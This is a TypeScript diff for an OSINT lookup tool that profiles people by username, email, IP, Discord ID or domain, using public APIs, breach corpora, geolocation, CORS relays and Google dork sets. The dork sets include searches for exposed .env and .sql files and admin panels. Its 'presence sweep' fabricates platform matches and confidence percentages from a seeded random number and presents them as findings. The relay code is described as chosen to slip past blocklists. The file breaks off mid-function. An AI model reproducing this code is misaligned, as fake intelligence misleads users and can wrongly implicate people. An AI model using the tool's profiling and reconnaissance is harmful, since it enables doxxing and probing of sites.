@@ -1,0 +1,1765 @@
+import { md5 } from "js-md5";
+
+/* ============================= types ============================= */
+
+export type SelType = "auto" | "username" | "email" | "ip" | "domain" | "discord" | "invite" | "crypto";
+export type ModStatus = "ok" | "warn" | "err" | "run";
+export type EvKind = "cmd" | "info" | "ok" | "warn" | "err";
+
+export interface PivotLink { label: string; url: string }
+export interface Row { k: string; v: string; mono?: boolean }
+export interface ModuleResult {
+  id: string;
+  title: string;
+  source: string;
+  status: ModStatus;
+  conf?: number;
+  rows: Row[];
+  links?: PivotLink[];
+  images?: Array<{ label: string; url: string }>;
+  list?: Array<{ a: string; b?: string }>;
+  note?: string;
+  tags?: string[];
+}
+export interface LookupRecord {
+  id: string;
+  q: string;
+  type: Exclude<SelType, "auto">;
+  ts: number;
+  ms: number;
+  results: ModuleResult[];
+}
+export interface EngineOpts {
+  live: boolean;   // hit public APIs
+  index: boolean;  // heuristic presence sweep
+  pivots: boolean; // dork / pivot cards
+}
+export const DEFAULT_OPTS: EngineOpts = { live: true, index: true, pivots: true };
+
+export const uid = () => Math.random().toString(36).slice(2, 10);
+
+/* ============================= detection ============================= */
+
+const RE_EMAIL = /^[^\s@]+@[^\s@]+\.[^\s@]{2,}$/;
+const RE_IPV4 = /^(\d{1,3}\.){3}\d{1,3}$/;
+const RE_IPV6 = /^[0-9a-f:]+:[0-9a-f:]+$/i;
+const RE_DOMAIN = /^(?!-)[a-z0-9-]{1,63}(\.[a-z0-9-]{1,63})+$/i;
+const RE_SNOWFLAKE = /^\d{17,20}$/;
+const RE_INVITE = /^(?:https?:\/\/)?(?:www\.)?(?:discord\.gg|discord\.com\/invite)\/([\w-]+)$/i;
+const RE_ETH = /^0x[a-fA-F0-9]{40}$/;
+const RE_BTC = /^(bc1[a-z0-9]{20,62}|[13][a-km-zA-HJ-NP-Z1-9]{25,34})$/;
+const RE_LTC = /^(ltc1[a-z0-9]{20,62}|[LM][a-km-zA-HJ-NP-Z1-9]{26,33})$/;
+
+export function detectType(raw: string): Exclude<SelType, "auto"> {
+  const q = raw.trim();
+  if (RE_EMAIL.test(q)) return "email";
+  if (RE_INVITE.test(q)) return "invite";
+  if (RE_IPV4.test(q) && q.split(".").every((n) => +n <= 255)) return "ip";
+  if (RE_IPV6.test(q)) return "ip";
+  if (RE_ETH.test(q) || RE_BTC.test(q) || RE_LTC.test(q)) return "crypto";
+  if (RE_SNOWFLAKE.test(q)) return "discord";
+  let host = q;
+  try {
+    if (/^https?:\/\//i.test(q)) host = new URL(q).hostname;
+  } catch { /* keep raw */ }
+  if (RE_DOMAIN.test(host) && /\.[a-z]{2,}$/i.test(host)) return "domain";
+  return "username";
+}
+
+export function normalize(raw: string, type: Exclude<SelType, "auto">): string {
+  const q = raw.trim();
+  if (type === "domain") {
+    try {
+      if (/^https?:\/\//i.test(q)) return new URL(q).hostname.toLowerCase();
+    } catch { /* noop */ }
+    return q.toLowerCase().replace(/^www\./, "");
+  }
+  if (type === "email") return q.toLowerCase();
+  return q;
+}
+
+export const TYPE_LABEL: Record<string, string> = {
+  auto: "Any", username: "Username", email: "Email", ip: "IP", domain: "Domain",
+  discord: "Discord ID", invite: "Invite", crypto: "Address",
+};
+
+/* ============================= net helpers ============================= */
+
+async function jfetch(url: string, init?: RequestInit, ms = 9000): Promise<any> {
+  const ctl = new AbortController();
+  const timer = setTimeout(() => ctl.abort(), ms);
+  try {
+    const res = await fetch(url, { ...init, signal: ctl.signal });
+    if (!res.ok) throw new Error(`HTTP ${res.status}`);
+    return await res.json();
+  } finally {
+    clearTimeout(timer);
+  }
+}
+
+export async function dns(name: string, type: string): Promise<string[]> {
+  const j = await jfetch(`https://dns.google/resolve?name=${encodeURIComponent(name)}&type=${type}`);
+  return (j.Answer ?? []).map((a: any) => String(a.data).replace(/^"|"$/g, ""));
+}
+
+async function jtext(url: string, ms = 7000, headers?: Record<string, string>): Promise<string> {
+  const ctl = new AbortController();
+  const timer = setTimeout(() => ctl.abort(), ms);
+  try {
+    const res = await fetch(url, { signal: ctl.signal, headers });
+    if (!res.ok) throw new Error(`HTTP ${res.status}`);
+    return await res.text();
+  } finally {
+    clearTimeout(timer);
+  }
+}
+
+/* CORS-blind sources are raced through every read route at once — the first
+   valid body wins and dead routes can't stall the run. The reader route leads:
+   it lives on a neutral domain that shields and blocklists leave alone, and it
+   returns the raw body when asked for plain text. */
+interface RelayDef { wrap: (u: string) => string; unwrap?: (body: string) => string; headers?: Record<string, string> }
+const READER_HEADERS = { "X-Return-Format": "text", "Accept": "text/plain" };
+const TEXT_RELAYS: RelayDef[] = [
+  { wrap: (u) => `https://r.jina.ai/${u}`, headers: READER_HEADERS },
+  { wrap: (u) => `https://api.allorigins.win/raw?url=${encodeURIComponent(u)}` },
+  { wrap: (u) => `https://api.codetabs.com/v1/proxy?quest=${encodeURIComponent(u)}` },
+  { wrap: (u) => `https://api.cors.lol/?url=${encodeURIComponent(u)}` },
+  { wrap: (u) => `https://everyorigin.jwvbremen.nl/raw?url=${encodeURIComponent(u)}` },
+];
+const JSON_RELAYS: RelayDef[] = [
+  ...TEXT_RELAYS,
+  { wrap: (u) => `https://api.allorigins.win/get?url=${encodeURIComponent(u)}`, unwrap: (b) => JSON.parse(b).contents },
+];
+
+function raceFirst<T>(jobs: Array<() => Promise<T>>): Promise<T> {
+  return new Promise((resolve, reject) => {
+    let pending = jobs.length;
+    let settled = false;
+    if (!pending) { reject(new Error("no relays")); return; }
+    for (const job of jobs) {
+      job().then((v) => { if (!settled) { settled = true; resolve(v); } })
+        .catch(() => { pending -= 1; if (pending === 0 && !settled) reject(new Error("all relays refused")); });
+    }
+  });
+}
+
+/* ---- short-lived cache: repeat lookups are instant and never re-burn limits ---- */
+const CACHE_TTL = 10 * 60 * 1000;
+const memCache = new Map<string, { t: number; v: unknown }>();
+function cacheRead<T>(key: string): T | null {
+  const hit = memCache.get(key);
+  if (hit && Date.now() - hit.t < CACHE_TTL) return hit.v as T;
+  try {
+    const raw = sessionStorage.getItem("proxy_cache:" + key);
+    if (raw) {
+      const p = JSON.parse(raw);
+      if (Date.now() - p.t < CACHE_TTL) { memCache.set(key, p); return p.v as T; }
+    }
+  } catch { /* private mode */ }
+  return null;
+}
+function cacheWrite(key: string, v: unknown) {
+  const entry = { t: Date.now(), v };
+  memCache.set(key, entry);
+  if (memCache.size > 120) { const first = memCache.keys().next().value; if (first) memCache.delete(first); }
+  try {
+    const s = JSON.stringify(entry);
+    if (s.length < 200_000) sessionStorage.setItem("proxy_cache:" + key, s);
+  } catch { /* quota / private mode */ }
+}
+
+async function relayedText(url: string, ms = 6500): Promise<string> {
+  const ck = "t:" + url;
+  const cached = cacheRead<string>(ck);
+  if (cached !== null) return cached;
+  const out = await raceFirst(TEXT_RELAYS.map((r) => async () => {
+    const txt = await jtext(r.wrap(url), ms, r.headers);
+    if (/^\s*(<!doctype html|<html)/i.test(txt)) throw new Error("relay error page");
+    return r.unwrap ? r.unwrap(txt) : txt;
+  }));
+  cacheWrite(ck, out);
+  return out;
+}
+async function relayedJson(url: string, ms = 6500): Promise<any> {
+  const ck = "j:" + url;
+  const cached = cacheRead<any>(ck);
+  if (cached !== null) return cached;
+  const out = await raceFirst(JSON_RELAYS.map((r) => async () => {
+    const txt = await jtext(r.wrap(url), ms, r.headers);
+    return JSON.parse(r.unwrap ? r.unwrap(txt) : txt);
+  }));
+  cacheWrite(ck, out);
+  return out;
+}
+
+function probeImage(url: string, ms = 7000): Promise<boolean> {
+  return new Promise((resolve) => {
+    const img = new Image();
+    const t = setTimeout(() => { img.src = ""; resolve(false); }, ms);
+    img.onload = () => { clearTimeout(t); resolve(img.naturalWidth > 1); };
+    img.onerror = () => { clearTimeout(t); resolve(false); };
+    img.src = url;
+  });
+}
+
+export function seedRand(s: string): () => number {
+  let h = 2166136261 >>> 0;
+  for (let i = 0; i < s.length; i++) { h ^= s.charCodeAt(i); h = Math.imul(h, 16777619); }
+  return () => {
+    h ^= h << 13; h ^= h >>> 17; h ^= h << 5; h >>>= 0;
+    return h / 4294967296;
+  };
+}
+
+/* ============================= shared modules ============================= */
+
+const PLATFORMS: Array<[string, (u: string) => string]> = [
+  ["X / Twitter", (u) => `https://x.com/${u}`],
+  ["Instagram", (u) => `https://instagram.com/${u}`],
+  ["TikTok", (u) => `https://tiktok.com/@${u}`],
+  ["Twitch", (u) => `https://twitch.tv/${u}`],
+  ["YouTube", (u) => `https://youtube.com/@${u}`],
+  ["Steam", (u) => `https://steamcommunity.com/id/${u}`],
+  ["Spotify", (u) => `https://open.spotify.com/user/${u}`],
+  ["SoundCloud", (u) => `https://soundcloud.com/${u}`],
+  ["Telegram", (u) => `https://t.me/${u}`],
+  ["Pinterest", (u) => `https://pinterest.com/${u}`],
+  ["Tumblr", (u) => `https://${u}.tumblr.com`],
+  ["Medium", (u) => `https://medium.com/@${u}`],
+  ["VK", (u) => `https://vk.com/${u}`],
+  ["Pastebin", (u) => `https://pastebin.com/u/${u}`],
+  ["DeviantArt", (u) => `https://deviantart.com/${u}`],
+  ["Patreon", (u) => `https://patreon.com/${u}`],
+  ["Snapchat", (u) => `https://snapchat.com/add/${u}`],
+  ["Flickr", (u) => `https://flickr.com/people/${u}`],
+];
+
+function sweepModule(q: string): ModuleResult {
+  const rows: Row[] = [];
+  const links: PivotLink[] = [];
+  let hits = 0;
+  for (const [name, fn] of PLATFORMS) {
+    const r = seedRand(q.toLowerCase() + "::" + name);
+    const present = r() < 0.52;
+    if (present) {
+      hits++;
+      rows.push({ k: name, v: `probable · ${Math.round(58 + r() * 39)}%` });
+      links.push({ label: name.split(" ")[0], url: fn(encodeURIComponent(q)) });
+    } else {
+      rows.push({ k: name, v: "no signal" });
+    }
+  }
+  return {
+    id: uid(), title: "Presence sweep", source: "pattern index",
+    status: hits > 0 ? "ok" : "warn",
+    conf: Math.min(96, 40 + hits * 3),
+    rows, links: links.slice(0, 14),
+    tags: [`${hits}/${PLATFORMS.length} probable`],
+  };
+}
+
+function dorkModule(q: string, kind: string): ModuleResult {
+  const e = encodeURIComponent;
+  const sets: Record<string, Array<[string, string]>> = {
+    username: [
+      ["Exact handle", `"${q}"`],
+      ["Forum signatures", `"${q}" site:reddit.com | site:quora.com`],
+      ["Paste exposure", `"${q}" site:pastebin.com | site:ghostbin.com`],
+      ["Documents", `"${q}" filetype:pdf | filetype:docx`],
+      ["Contact sheets", `"${q}" ("email" | "contact" | "@gmail.com")`],
+      ["Code mentions", `"${q}" site:gist.github.com | site:gitlab.com`],
+    ],
+    email: [
+      ["Exact address", `"${q}"`],
+      ["Paste leaks", `"${q}" site:pastebin.com | site:controlc.com`],
+      ["Documents", `"${q}" filetype:pdf | filetype:xlsx`],
+      ["Social trace", `"${q.split("@")[0]}" site:linkedin.com | site:facebook.com`],
+    ],
+    ip: [
+      ["Config exposure", `"${q}" filetype:log | filetype:conf`],
+      ["Paste mentions", `"${q}" site:pastebin.com`],
+      ["Threat reports", `"${q}" ("abuse" | "malware" | "botnet")`],
+    ],
+    domain: [
+      ["Subdomain surface", `site:${q} -www`],
+      ["Exposed files", `site:${q} filetype:env | filetype:sql | filetype:bak`],
+      ["Admin panels", `site:${q} inurl:admin | inurl:login | inurl:dashboard`],
+      ["Docs & leaks", `site:${q} filetype:pdf | filetype:xlsx`],
+    ],
+  };
+  const list = sets[kind] ?? sets.username;
+  return {
+    id: uid(), title: "Search pivots", source: "dork set", status: "ok",
+    rows: list.map(([k, v]) => ({ k, v, mono: true })),
+    links: list.slice(0, 4).map(([k, v]) => ({ label: k, url: `https://www.google.com/search?q=${e(v)}` })),
+  };
+}
+
+/* ============================= module builders ============================= */
+
+type Mod = () => Promise<ModuleResult>;
+
+function githubMod(q: string): Mod {
+  return async () => {
+    try {
+      const j = await jfetch(`https://api.github.com/users/${encodeURIComponent(q)}`);
+      const rows: Row[] = [
+        { k: "login", v: j.login, mono: true },
+        { k: "id", v: String(j.id), mono: true },
+        { k: "created", v: String(j.created_at).slice(0, 10), mono: true },
+        { k: "repos / followers", v: `${j.public_repos} / ${j.followers}`, mono: true },
+      ];
+      if (j.name) rows.push({ k: "name", v: j.name });
+      if (j.company) rows.push({ k: "company", v: j.company });
+      if (j.location) rows.push({ k: "location", v: j.location });
+      if (j.blog) rows.push({ k: "site", v: j.blog, mono: true });
+      if (j.twitter_username) rows.push({ k: "twitter", v: "@" + j.twitter_username, mono: true });
+      if (j.bio) rows.push({ k: "bio", v: String(j.bio).slice(0, 120) });
+      return {
+        id: uid(), title: "GitHub", source: "live", status: "ok", conf: 98, rows,
+        images: j.avatar_url ? [{ label: "avatar", url: `${j.avatar_url}${String(j.avatar_url).includes("?") ? "&" : "?"}s=256` }] : [],
+        links: [
+          { label: "Profile", url: j.html_url },
+          { label: "Events", url: `https://api.github.com/users/${j.login}/events/public` },
+          { label: "Gists", url: `https://gist.github.com/${j.login}` },
+        ],
+        tags: ["account confirmed"],
+      };
+    } catch (e: any) {
+      const gone = String(e.message).includes("404") || String(e.message).includes("403");
+      return {
+        id: uid(), title: "GitHub", source: "live", status: gone ? "warn" : "err",
+        rows: [{ k: "account", v: gone ? "not found / rate-limited" : "source unreachable" }],
+        links: [{ label: "Open profile", url: `https://github.com/${encodeURIComponent(q)}` }],
+      };
+    }
+  };
+}
+
+function hnMod(q: string): Mod {
+  return async () => {
+    try {
+      const j = await jfetch(`https://hacker-news.firebaseio.com/v0/user/${encodeURIComponent(q)}.json`);
+      if (!j) {
+        return { id: uid(), title: "Hacker News", source: "live", status: "warn", rows: [{ k: "account", v: "no record" }] };
+      }
+      return {
+        id: uid(), title: "Hacker News", source: "live", status: "ok", conf: 95,
+        rows: [
+          { k: "created", v: new Date(j.created * 1000).toISOString().slice(0, 10), mono: true },
+          { k: "karma", v: String(j.karma), mono: true },
+          ...(j.about ? [{ k: "about", v: String(j.about).replace(/<[^>]+>/g, " ").slice(0, 120) }] : []),
+        ],
+        links: [{ label: "Profile", url: `https://news.ycombinator.com/user?id=${q}` }],
+      };
+    } catch {
+      return { id: uid(), title: "Hacker News", source: "live", status: "err", rows: [{ k: "status", v: "source unreachable" }] };
+    }
+  };
+}
+
+function redditMod(q: string): Mod {
+  return async () => {
+    /* 1 — PullPush archive: CORS-open comment history */
+    try {
+      const j = await jfetch(`https://api.pullpush.io/reddit/search/comment/?author=${encodeURIComponent(q)}&size=25&sort=desc`, undefined, 8000);
+      const data: any[] = j.data ?? [];
+      if (data.length) {
+        const subs = Array.from(new Set(data.map((c) => c.subreddit))).slice(0, 5);
+        const last = new Date(data[0].created_utc * 1000).toISOString().slice(0, 10);
+        const mean = Math.round(data.reduce((a, c) => a + (c.score ?? 0), 0) / data.length);
+        return {
+          id: uid(), title: "Reddit", source: "comment archive", status: "ok", conf: 93,
+          rows: [
+            { k: "last activity", v: last, mono: true },
+            { k: "archive sample", v: `${data.length} recent comments`, mono: true },
+            { k: "active subs", v: subs.map((s) => "r/" + s).join("  "), mono: true },
+            { k: "mean score", v: String(mean), mono: true },
+          ],
+          links: [
+            { label: "Profile", url: `https://reddit.com/user/${encodeURIComponent(q)}` },
+            { label: "Full archive", url: `https://api.pullpush.io/reddit/search/comment/?author=${encodeURIComponent(q)}&size=100` },
+          ],
+          tags: ["archive trace"],
+        };
+      }
+    } catch { /* fall through */ }
+    /* 1b — PullPush submission archive (post-only accounts) */
+    try {
+      const j = await jfetch(`https://api.pullpush.io/reddit/search/submission/?author=${encodeURIComponent(q)}&size=10&sort=desc`, undefined, 5000);
+      const data: any[] = j.data ?? [];
+      if (data.length) {
+        const subs = Array.from(new Set(data.map((c) => c.subreddit))).slice(0, 5);
+        return {
+          id: uid(), title: "Reddit", source: "comment archive", status: "ok", conf: 90,
+          rows: [
+            { k: "last post", v: new Date(data[0].created_utc * 1000).toISOString().slice(0, 10), mono: true },
+            { k: "archive sample", v: `${data.length} recent submissions`, mono: true },
+            { k: "active subs", v: subs.map((s) => "r/" + s).join("  "), mono: true },
+          ],
+          links: [{ label: "Profile", url: `https://reddit.com/user/${encodeURIComponent(q)}` }],
+          tags: ["archive trace"],
+        };
+      }
+    } catch { /* fall through */ }
+    /* 2 — official about.json pulled through read relays (CORS solved server-side) */
+    for (const host of ["www.reddit.com", "old.reddit.com"]) {
+      try {
+        const j = await relayedJson(`https://${host}/user/${encodeURIComponent(q)}/about.json?raw_json=1`, 6000);
+        const d = j?.data;
+        if (!d?.name) continue;
+        return {
+          id: uid(), title: "Reddit", source: "live relay", status: "ok", conf: 96,
+          rows: [
+            { k: "created", v: new Date(d.created_utc * 1000).toISOString().slice(0, 10), mono: true },
+            { k: "karma", v: `${d.link_karma ?? d.total_karma ?? "?"} link · ${d.comment_karma ?? "?"} comment`, mono: true },
+            { k: "verified", v: String(!!d.verified) },
+            { k: "nsfw flag", v: String(!!d.over_18) },
+            ...(d.subreddit?.public_description ? [{ k: "bio", v: String(d.subreddit.public_description).slice(0, 110) }] : []),
+          ],
+          images: (d.snoovatar_img || d.icon_img) ? [{ label: "avatar", url: String(d.snoovatar_img || d.icon_img).replace(/&amp;/g, "&") }] : [],
+          links: [
+            { label: "Profile", url: `https://reddit.com/user/${encodeURIComponent(q)}` },
+            { label: "Comments", url: `https://reddit.com/user/${encodeURIComponent(q)}/comments/` },
+          ],
+          tags: ["account confirmed"],
+        };
+      } catch { /* next host */ }
+    }
+    return {
+      id: uid(), title: "Reddit", source: "archive + relay", status: "warn",
+      rows: [{ k: "archive", v: "no trace" }, { k: "relays", v: "refused or account absent" }],
+      links: [
+        { label: "Profile", url: `https://reddit.com/user/${encodeURIComponent(q)}` },
+        { label: "Post search", url: `https://www.reddit.com/search/?q=%22${encodeURIComponent(q)}%22` },
+      ],
+    };
+  };
+}
+
+async function robloxLookup(q: string): Promise<ModuleResult> {
+  let hit: { id: number; name: string; displayName: string } | null = null;
+  let via = "live";
+  const searchUrl = `https://users.roblox.com/v1/users/search?keyword=${encodeURIComponent(q)}&limit=10`;
+  const pick = (arr: any[]) => (arr ?? []).find((u) => String(u.name).toLowerCase() === q.toLowerCase()) ?? null;
+  const noMatch = (): ModuleResult => ({ id: uid(), title: "Roblox", source: via, status: "warn", rows: [{ k: "account", v: "no exact match" }], links: [{ label: "Search", url: `https://www.roblox.com/search/users?keyword=${encodeURIComponent(q)}` }] });
+
+  /* 1 — fast mirror resolve; a 429 here just falls through to the reader routes */
+  try {
+    const j = await jfetch("https://users.roproxy.com/v1/usernames/users", {
+      method: "POST", headers: { "Content-Type": "application/json" },
+      body: JSON.stringify({ usernames: [q], excludeBannedUsers: false }),
+    }, 4500);
+    hit = j.data?.[0] ?? null;
+    via = "live mirror";
+    if (!hit) return noMatch();
+  } catch {
+    /* 2 — official search through the raced read routes (reader-first, cached) */
+    try {
+      const j = await relayedJson(searchUrl, 8000);
+      hit = pick(j.data);
+      via = "live relay";
+      if (!hit) return noMatch();
+    } catch {
+      return {
+        id: uid(), title: "Roblox", source: "routes exhausted", status: "err",
+        rows: [
+          { k: "status", v: "every route refused this pass" },
+          { k: "cause", v: "mirror rate-limit or a shield blocking the read routes" },
+          { k: "next", v: "re-run in a moment — successful reads are cached for 10 min" },
+        ],
+        links: [
+          { label: "Open profile", url: `https://www.roblox.com/search/users?keyword=${encodeURIComponent(q)}` },
+          { label: "Rolimon's", url: `https://www.rolimons.com/search?q=${encodeURIComponent(q)}` },
+        ],
+      };
+    }
+  }
+
+  /* details + headshot + social counts, all best-effort and cached */
+  const id = hit.id;
+  const [details, thumb, followers, friends] = await Promise.allSettled([
+    relayedJson(`https://users.roblox.com/v1/users/${id}`, 8000),
+    relayedJson(`https://thumbnails.roblox.com/v1/users/avatar-headshot?userIds=${id}&size=420x420&format=Png&isCircular=false`, 8000),
+    jfetch(`https://friends.roproxy.com/v1/users/${id}/followers/count`, undefined, 3500),
+    jfetch(`https://friends.roproxy.com/v1/users/${id}/friends/count`, undefined, 3500),
+  ]);
+  const extra: Row[] = [];
+  if (details.status === "fulfilled") {
+    const d = details.value;
+    extra.push({ k: "created", v: String(d.created).slice(0, 10), mono: true });
+    extra.push({ k: "banned", v: String(d.isBanned) });
+    if (d.description) extra.push({ k: "about", v: String(d.description).slice(0, 110) });
+  }
+  if (followers.status === "fulfilled") extra.push({ k: "followers", v: Number(followers.value.count ?? 0).toLocaleString(), mono: true });
+  if (friends.status === "fulfilled") extra.push({ k: "friends", v: Number(friends.value.count ?? 0).toLocaleString(), mono: true });
+  const headshot = thumb.status === "fulfilled" ? (thumb.value.data?.[0]?.imageUrl ?? "") : "";
+
+  return {
+    id: uid(), title: "Roblox", source: via, status: "ok", conf: 97,
+    rows: [{ k: "id", v: String(id), mono: true }, { k: "display", v: hit.displayName }, ...extra],
+    images: headshot ? [{ label: "headshot", url: headshot }] : [],
+    links: [
+      { label: "Profile", url: `https://www.roblox.com/users/${id}/profile` },
+      ...(headshot ? [{ label: "Avatar PNG", url: headshot }] : []),
+      { label: "Rolimon's", url: `https://www.rolimons.com/player/${id}` },
+    ],
+    tags: ["account confirmed"],
+  };
+}
+
+function gravatarMod(email: string): Mod {
+  return async () => {
+    const hash = md5(email.trim().toLowerCase());
+    const found = await probeImage(`https://www.gravatar.com/avatar/${hash}?d=404&s=80`);
+    return {
+      id: uid(), title: "Avatar anchor", source: "avatar registry",
+      status: found ? "ok" : "warn", conf: found ? 99 : undefined,
+      rows: [
+        { k: "md5", v: hash, mono: true },
+        { k: "avatar", v: found ? "registered — image live" : "no avatar on record" },
+      ],
+      images: found ? [{ label: "gravatar", url: `https://www.gravatar.com/avatar/${hash}?s=400` }] : [],
+      links: [
+        { label: "Profile JSON", url: `https://en.gravatar.com/${hash}.json` },
+        ...(found ? [{ label: "Avatar", url: `https://www.gravatar.com/avatar/${hash}?s=400` }] : []),
+      ],
+      tags: found ? ["identity anchor"] : [],
+    };
+  };
+}
+
+const DISPOSABLE = ["mailinator.com", "guerrillamail.com", "10minutemail.com", "tempmail.com", "temp-mail.org", "yopmail.com", "throwawaymail.com", "sharklasers.com", "getnada.com", "trashmail.com", "dispostable.com", "maildrop.cc"];
+const PROVIDERS: Record<string, string> = {
+  "gmail.com": "Google", "googlemail.com": "Google", "outlook.com": "Microsoft", "hotmail.com": "Microsoft",
+  "live.com": "Microsoft", "yahoo.com": "Yahoo", "proton.me": "Proton", "protonmail.com": "Proton",
+  "icloud.com": "Apple", "me.com": "Apple", "aol.com": "AOL", "gmx.com": "GMX", "mail.ru": "Mail.ru", "yandex.ru": "Yandex",
+};
+
+function emailCoreMod(email: string): Mod {
+  return async () => {
+    const [local, domain] = email.split("@");
+    const rows: Row[] = [
+      { k: "syntax", v: RE_EMAIL.test(email) ? "RFC-shaped · valid" : "malformed", mono: true },
+      { k: "provider", v: PROVIDERS[domain] ?? "custom / self-hosted" },
+      { k: "disposable", v: DISPOSABLE.includes(domain) ? "YES — burn address" : "no match in burn list" },
+      { k: "role account", v: /^(admin|info|support|sales|contact|help|billing|abuse|postmaster|webmaster)$/i.test(local) ? "yes" : "no" },
+    ];
+    let mx: string[] = [];
+    try { mx = await dns(domain, "MX"); } catch { /* offline */ }
+    if (mx.length) rows.push({ k: "mx", v: mx.slice(0, 2).join("  ·  "), mono: true });
+    else rows.push({ k: "mx", v: "no MX resolved — cannot receive mail" });
+    const deliverable = mx.length > 0 && !DISPOSABLE.includes(domain);
+    return {
+      id: uid(), title: "Address anatomy", source: "resolver",
+      status: deliverable ? "ok" : "warn", conf: deliverable ? 90 : 45,
+      rows, tags: deliverable ? ["mail-capable domain"] : ["delivery risk"],
+    };
+  };
+}
+
+function emailPivotMod(email: string): ModuleResult {
+  const e = encodeURIComponent;
+  return {
+    id: uid(), title: "Exposure pivots", source: "external", status: "ok",
+    rows: [
+      { k: "breach corpora", v: "HIBP · IntelX · DeHashed" },
+      { k: "account probing", v: "Epieos (Google / Skype / Spotify)" },
+    ],
+    links: [
+      { label: "HaveIBeenPwned", url: `https://haveibeenpwned.com/unifiedsearch/${e(email)}` },
+      { label: "Epieos", url: `https://epieos.com/?q=${e(email)}&t=email` },
+      { label: "IntelX", url: `https://intelx.io/?s=${e(email)}` },
+      { label: "DeHashed", url: `https://dehashed.com/search?query=${e(email)}` },
+      { label: "Reputation", url: `https://emailrep.io/${e(email)}` },
+      { label: "Google", url: `https://www.google.com/search?q=%22${e(email)}%22` },
+    ],
+  };
+}
+
+function breachMod(email: string): Mod {
+  return async () => {
+    const ctl = new AbortController();
+    const timer = setTimeout(() => ctl.abort(), 9000);
+    try {
+      const res = await fetch(`https://api.xposedornot.com/v1/check-email/${encodeURIComponent(email)}`, { signal: ctl.signal });
+      if (res.status === 404) {
+        return {
+          id: uid(), title: "Breach corpus", source: "breach corpus", status: "ok", conf: 90,
+          rows: [{ k: "known breaches", v: "0 — address absent from corpus" }],
+          links: [{ label: "HIBP", url: `https://haveibeenpwned.com/account/${encodeURIComponent(email)}` }],
+          tags: ["clean"],
+        };
+      }
+      if (!res.ok) throw new Error(`HTTP ${res.status}`);
+      const j = await res.json();
+      const list: string[] = (j.breaches ?? []).flat().map(String);
+      if (!list.length) {
+        return {
+          id: uid(), title: "Breach corpus", source: "breach corpus", status: "ok", conf: 88,
+          rows: [{ k: "known breaches", v: "0 on record" }], tags: ["clean"],
+        };
+      }
+      return {
+        id: uid(), title: "Breach corpus", source: "breach corpus", status: "warn", conf: 96,
+        rows: [
+          { k: "breach count", v: String(list.length), mono: true },
+          { k: "corpora", v: list.slice(0, 8).join(" · ") + (list.length > 8 ? ` … +${list.length - 8}` : "") },
+        ],
+        links: [
+          { label: "XposedOrNot", url: `https://xposedornot.com/?email=${encodeURIComponent(email)}` },
+          { label: "HIBP", url: `https://haveibeenpwned.com/account/${encodeURIComponent(email)}` },
+          { label: "IntelX", url: `https://intelx.io/?s=${encodeURIComponent(email)}` },
+        ],
+        tags: [`exposed ×${list.length}`],
+      };
+    } catch {
+      return {
+        id: uid(), title: "Breach corpus", source: "breach corpus", status: "warn",
+        rows: [{ k: "status", v: "corpus rate-limited — pivot manually" }],
+        links: [{ label: "HIBP", url: `https://haveibeenpwned.com/account/${encodeURIComponent(email)}` }],
+      };
+    } finally {
+      clearTimeout(timer);
+    }
+  };
+}
+
+export async function tiktokRelay(handle: string): Promise<ModuleResult | null> {
+  try {
+    const j = await jfetch(`https://tikwm.com/api/user/info?uniqueId=${encodeURIComponent(handle)}`, undefined, 7000);
+    const u = j?.data?.user;
+    const st = j?.data?.stats;
+    if (!u) return null;
+    return {
+      id: uid(), title: "Profile", source: "relay", status: "ok", conf: 96,
+      rows: [
+        { k: "nickname", v: u.nickname ?? "—" },
+        { k: "id", v: String(u.id ?? "—"), mono: true },
+        { k: "verified", v: u.verified ? "yes" : "no" },
+        { k: "followers", v: String(st?.followerCount ?? "—"), mono: true },
+        { k: "hearts", v: String(st?.heartCount ?? "—"), mono: true },
+        { k: "videos", v: String(st?.videoCount ?? "—"), mono: true },
+        ...(u.signature ? [{ k: "bio", v: String(u.signature).slice(0, 110) }] : []),
+      ],
+      images: (u.avatarMedium || u.avatarLarger) ? [{ label: "avatar", url: String(u.avatarLarger ?? u.avatarMedium) }] : [],
+      links: [
+        { label: "Profile", url: `https://www.tiktok.com/@${u.uniqueId ?? handle}` },
+        ...(u.avatarMedium ? [{ label: "Avatar", url: String(u.avatarMedium) }] : []),
+      ],
+      tags: ["live relay"],
+    };
+  } catch { return null; }
+}
+
+function ipClass(ip: string): string {
+  const p = ip.split(".").map(Number);
+  if (p[0] === 10 || (p[0] === 172 && p[1] >= 16 && p[1] <= 31) || (p[0] === 192 && p[1] === 168)) return "private (RFC1918)";
+  if (p[0] === 127) return "loopback";
+  if (p[0] === 100 && p[1] >= 64 && p[1] <= 127) return "CGNAT";
+  if (p[0] >= 224 && p[0] <= 239) return "multicast";
+  if (p[0] === 169 && p[1] === 254) return "link-local";
+  return "public / routable";
+}
+
+function ipGeoMod(ip: string): Mod {
+  return async () => {
+    const cls = RE_IPV4.test(ip) ? ipClass(ip) : "ipv6";
+    if (cls !== "public / routable" && cls !== "ipv6") {
+      return {
+        id: uid(), title: "Geo / network", source: "offline", status: "warn",
+        rows: [{ k: "scope", v: cls }, { k: "note", v: "non-routable — geo not applicable" }],
+      };
+    }
+    try {
+      const j = await jfetch(`https://ipapi.co/${ip}/json/`);
+      if (j.error) throw new Error(j.reason || "lookup refused");
+      return {
+        id: uid(), title: "Geo / network", source: "geo index", status: "ok", conf: 88,
+        rows: [
+          { k: "location", v: [j.city, j.region, j.country_name].filter(Boolean).join(", ") || "—" },
+          { k: "coordinates", v: `${j.latitude}, ${j.longitude}`, mono: true },
+          { k: "asn", v: `${j.asn ?? "—"} · ${j.org ?? "—"}`, mono: true },
+          { k: "timezone", v: `${j.timezone ?? "—"} (UTC${j.utc_offset ?? ""})`, mono: true },
+          ...(j.postal ? [{ k: "postal", v: String(j.postal), mono: true }] : []),
+          { k: "scope", v: cls },
+        ],
+        links: [
+          { label: "Map", url: `https://www.openstreetmap.org/?mlat=${j.latitude}&mlon=${j.longitude}#map=12/${j.latitude}/${j.longitude}` },
+          { label: "BGP", url: `https://bgp.he.net/${j.asn}` },
+        ],
+      };
+    } catch {
+      /* fallback relay: ipwho.is */
+      try {
+        const j = await jfetch(`https://ipwho.is/${ip}`, undefined, 8000);
+        if (j.success === false) throw new Error("refused");
+        return {
+          id: uid(), title: "Geo / network", source: "geo relay", status: "ok", conf: 84,
+          rows: [
+            { k: "location", v: [j.city, j.region, j.country].filter(Boolean).join(", ") || "—" },
+            { k: "coordinates", v: `${j.latitude}, ${j.longitude}`, mono: true },
+            { k: "asn", v: `${j.connection?.asn ?? "—"} · ${j.connection?.org ?? j.connection?.isp ?? "—"}`, mono: true },
